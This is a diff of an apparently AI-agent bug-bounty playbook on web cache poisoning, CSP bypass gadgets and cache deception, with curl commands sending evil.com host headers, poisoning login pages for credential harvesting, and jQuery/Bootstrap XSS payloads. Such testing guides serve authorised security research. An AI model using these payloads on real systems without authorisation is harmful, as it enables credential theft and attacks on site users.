@@ -11,6 +11,7 @@ Other agents cover injection, smuggling, and infrastructure. You own: unkeyed he
 This pattern appeared 2 times in the top 100 reports against a major financial platform, paying $18-20K.
 
 **Step 1: Identify unkeyed headers**
+
 ```bash
 # Test each header individually
 for header in "X-Forwarded-Host: evil.com" "X-Original-URL: /admin" "X-Rewrite-URL: /secret" "X-Forwarded-For: 127.0.0.1" "X-Host: evil.com" "X-Forwarded-Proto: https"; do
@@ -20,6 +21,7 @@ done
 ```
 
 **Step 2: Check if response is cached**
+
 ```bash
 # Send same request twice
 # First: X-Cache: MISS
@@ -29,6 +31,7 @@ curl -sI "https://target.com/page" | grep -i "cache-control\|x-cache\|x-cf\|age\
 ```
 
 **Step 3: Poison the cache**
+
 ```bash
 # Send poisoned request
 curl -s -H "X-Forwarded-Host: evil.com" "https://target.com/page"
@@ -40,6 +43,7 @@ curl -sI "https://target.com/page" | grep "X-Cache: HIT"
 ```
 
 **Step 4: XSS in poisoned response**
+
 ```bash
 # If header is reflected in response body
 curl -s -H "X-Forwarded-Host: <script>alert(1)</script>" "https://target.com/page"
@@ -50,6 +54,7 @@ curl -s -H "X-Forwarded-Host: <script>alert(1)</script>" "https://target.com/pag
 ### High-Value Cache Poisoning Targets
 
 **Login pages:**
+
 ```bash
 # Poison login page with credential-harvesting form
 curl -s -H "X-Forwarded-Host: evil.com" "https://target.com/login"
@@ -59,6 +64,7 @@ curl -s -H "X-Forwarded-Host: evil.com" "https://target.com/login"
 ```
 
 **API responses:**
+
 ```bash
 # Poison API endpoint with malicious redirect
 curl -s -H "X-Original-URL: https://evil.com" "https://target.com/api/config"
@@ -71,6 +77,7 @@ curl -s -H "X-Original-URL: https://evil.com" "https://target.com/api/config"
 PayPal's CSP was bypassed using older jQuery libraries on scope domains.
 
 **Finding CSP bypass gadgets:**
+
 ```bash
 # Find older JS libraries on scope domains
 curl -s "https://target.com" | grep -oP 'src="[^"]*\.js"' | while read js; do
@@ -84,6 +91,7 @@ grep -r "jquery" --include="*.js" /tmp/jsfiles/ | grep -v "min.js" | sort
 ```
 
 **jQuery CSP bypass (proven pattern):**
+
 ```html
 <!-- jQuery < 3.0 converts <script> tags to DOM elements -->
 <input id=x style="display:none">
@@ -91,6 +99,7 @@ grep -r "jquery" --include="*.js" /tmp/jsfiles/ | grep -v "min.js" | sort
 ```
 
 **Bootstrap gadget bypass:**
+
 ```html
 <!-- Bootstrap < 3.4.1 data-target XSS -->
 <div data-toggle="modal" data-target="<script>alert(1)</script>">
@@ -111,6 +120,7 @@ curl -s "https://target.com/account/dashboard.json"
 ```
 
 **Testing checklist:**
+
 ```bash
 # Test various extensions
 for ext in css js json xml pdf png jpg gif; do
@@ -193,7 +203,6 @@ cached_response_served_to: all-users | authenticated-users | specific-path
 ```
 
 ## Rules
-
 
 - Cache poisoning alone is informational — must chain to XSS or data theft for paid bounty
 - Always verify with a clean browser (no cookies, no cache) after poisoning
